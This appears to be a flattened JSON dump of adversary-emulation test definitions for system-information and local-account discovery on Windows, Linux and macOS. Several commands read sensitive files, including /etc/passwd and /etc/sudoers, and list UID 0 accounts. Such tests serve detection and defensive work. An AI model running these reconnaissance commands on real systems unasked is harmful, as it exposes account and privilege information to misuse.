+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"executor","command"],"type":"String","value":"Get-CimInstance Win32_OperatingSystem | Select-Object Caption, Version, ServicePackMajorVersion, OSArchitecture, CSName, WindowsDirectory | Out-null"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",33,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"description"],"type":"String","value":"Ver command shows information about os version."}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"name"],"type":"String","value":"Check OS version via \"ver\" command"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"auto_generated_guid"],"type":"String","value":"f6ecb109-df24-4303-8d85-1987dbae6160"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"executor","command"],"type":"String","value":"ver"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",34,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"description"],"type":"String","value":"The command shows all available volume shadow copies, along with their creation time and location."}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"name"],"type":"String","value":"Display volume shadow copies with \"vssadmin\""}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"auto_generated_guid"],"type":"String","value":"7161b085-816a-491f-bab4-d68e974b7995"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"executor","command"],"type":"String","value":"vssadmin.exe list shadows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"executor","elevation_required"],"type":"Boolean","value":true}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",35,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"description"],"type":"String","value":"This action demonstrates how an attacker might gather a system's region and language settings using PowerShell, which could aid in profiling \nthe machine's location and user language preferences. The command outputs system locale details to a temporary file for further analysis.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"name"],"type":"String","value":"Identify System Locale and Regional Settings with PowerShell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"auto_generated_guid"],"type":"String","value":"ce479c1a-e8fa-42b2-812a-96b0f2f4d28a"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"executor","command"],"type":"String","value":"powershell.exe -c \"Get-Culture | Format-List | Out-File -FilePath %TMP%\\a.txt\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"executor","cleanup_command"],"type":"String","value":"cmd.exe /c del \"%TMP%\\a.txt\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",36,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"description"],"type":"String","value":"This test simulates an attacker attempting to list the available drives on the system to gather data about file storage locations.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"name"],"type":"String","value":"Enumerate Available Drives via gdr"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"auto_generated_guid"],"type":"String","value":"c187c9bc-4511-40b3-aa10-487b2c70b6a5"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"executor","command"],"type":"String","value":"powershell.exe -c \"gdr -PSProvider 'FileSystem'\"\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",37,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"description"],"type":"String","value":"Identify the Operating System Product Name via registry with the reg.exe command.\nUpon execution, the OS Product Name will be displayed.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"name"],"type":"String","value":"Discover OS Product Name via Registry"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"auto_generated_guid"],"type":"String","value":"be3b5fe3-a575-4fb8-83f6-ad4a68dd5ce7"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"executor","command"],"type":"String","value":"reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",38,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"description"],"type":"String","value":"Identify the Operating System Build Number via registry with the reg.exe command.\nUpon execution, the OS Build Number will be displayed.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"name"],"type":"String","value":"Discover OS Build Number via Registry"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"auto_generated_guid"],"type":"String","value":"acfcd709-0013-4f1e-b9ee-bc1e7bafaaec"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"executor","command"],"type":"String","value":"reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuildNumber\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",39,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"description"],"type":"String","value":"Upon execution, displays the system's hardware UUID. Used in BlackCat ransomware to generate a recovery URL.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"name"],"type":"String","value":"Get System Hardware UUID Via wmic.exe"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"auto_generated_guid"],"type":"String","value":"cd6fc00d-ad6e-431c-832c-33e97ab9218f"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"executor","command"],"type":"String","value":"wmic csproduct get UUID\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",40,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["attack_technique"],"type":"String","value":"T1082"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":[],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["display_name"],"type":"String","value":"Account Discovery: Local Account"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests"],"type":"List`1","value":11}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0],"type":"Hashtable","value":6}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"name"],"type":"String","value":"Enumerate all accounts (Local)"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"input_arguments"],"type":"Hashtable","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"input_arguments","output_file"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"input_arguments","output_file","description"],"type":"String","value":"Path where captured results will be placed"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"input_arguments","output_file","type"],"type":"String","value":"path"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"input_arguments","output_file","default"],"type":"String","value":"/tmp/T1087.001.txt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"description"],"type":"String","value":"Enumerate all accounts by copying /etc/passwd to another file\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"executor"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"executor","command"],"type":"String","value":"cat /etc/passwd > #{output_file}\ncat #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"executor","cleanup_command"],"type":"String","value":"rm -f #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",0,"auto_generated_guid"],"type":"String","value":"f8aab3dd-5990-4bf8-b8ab-2226c951696f"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1],"type":"Hashtable","value":6}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"supported_platforms"],"type":"List`1","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"supported_platforms",1],"type":"String","value":"macos"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"name"],"type":"String","value":"View sudoers access"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"input_arguments"],"type":"Hashtable","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"input_arguments","output_file"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"input_arguments","output_file","description"],"type":"String","value":"Path where captured results will be placed"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"input_arguments","output_file","type"],"type":"String","value":"path"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"input_arguments","output_file","default"],"type":"String","value":"/tmp/T1087.001.txt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"description"],"type":"String","value":"(requires root)\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"executor"],"type":"Hashtable","value":4}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"executor","command"],"type":"String","value":"if [ -f /etc/sudoers ]; then sudo cat /etc/sudoers > #{output_file}; fi;\nif [ -f /usr/local/etc/sudoers ]; then sudo cat /usr/local/etc/sudoers > #{output_file}; fi;\ncat #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"executor","elevation_required"],"type":"Boolean","value":true}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"executor","cleanup_command"],"type":"String","value":"rm -f #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",1,"auto_generated_guid"],"type":"String","value":"fed9be70-0186-4bde-9f8a-20945f9370c2"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2],"type":"Hashtable","value":6}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"supported_platforms"],"type":"List`1","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"supported_platforms",1],"type":"String","value":"macos"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"name"],"type":"String","value":"View accounts with UID 0"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"input_arguments"],"type":"Hashtable","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"input_arguments","output_file"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"input_arguments","output_file","description"],"type":"String","value":"Path where captured results will be placed"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"input_arguments","output_file","type"],"type":"String","value":"path"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"input_arguments","output_file","default"],"type":"String","value":"/tmp/T1087.001.txt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"description"],"type":"String","value":"View accounts with UID 0\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"executor"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"executor","command"],"type":"String","value":"grep 'x:0:' /etc/passwd > #{output_file}\ngrep '*:0:' /etc/passwd >> #{output_file}\ncat #{output_file} 2>/dev/null\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"executor","cleanup_command"],"type":"String","value":"rm -f #{output_file} 2>/dev/null\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",2,"auto_generated_guid"],"type":"String","value":"c955a599-3653-4fe5-b631-f11c00eb0397"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3],"type":"Hashtable","value":7}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"supported_platforms"],"type":"List`1","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"supported_platforms",1],"type":"String","value":"macos"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"name"],"type":"String","value":"List opened files by user"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependency_executor_name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"description"],"type":"String","value":"List opened files by user\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"executor","command"],"type":"String","value":"username=$(id -u -n) && lsof -u $username\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"auto_generated_guid"],"type":"String","value":"7e46c7a5-0142-45be-a858-1a3ecb4fd3cb"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependencies"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependencies",0],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependencies",0,"description"],"type":"String","value":"check if lsof exists\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependencies",0,"prereq_command"],"type":"String","value":"which lsof\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",3,"dependencies",0,"get_prereq_command"],"type":"String","value":"(which pkg && pkg install -y lsof)||(which yum && yum -y install lsof)||(which apt-get && DEBIAN_FRONTEND=noninteractive apt-get install -y lsof)\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4],"type":"Hashtable","value":8}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"executor"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"executor","command"],"type":"String","value":"[ \"$(uname)\" = 'FreeBSD' ] && cmd=\"lastlogin\" || cmd=\"lastlog\" \n$cmd > #{output_file}\ncat #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"executor","cleanup_command"],"type":"String","value":"rm -f #{output_file}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"name"],"type":"String","value":"Show if a user account has ever logged in remotely"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"input_arguments"],"type":"Hashtable","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"input_arguments","output_file"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"input_arguments","output_file","description"],"type":"String","value":"Path where captured results will be placed"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"input_arguments","output_file","type"],"type":"String","value":"path"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"input_arguments","output_file","default"],"type":"String","value":"/tmp/T1087.001.txt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"description"],"type":"String","value":"Show if a user account has ever logged in remotely\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependency_executor_name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"auto_generated_guid"],"type":"String","value":"0f0b6a29-08c3-44ad-a30b-47fd996b2110"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependencies"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependencies",0],"type":"Hashtable","value":3}
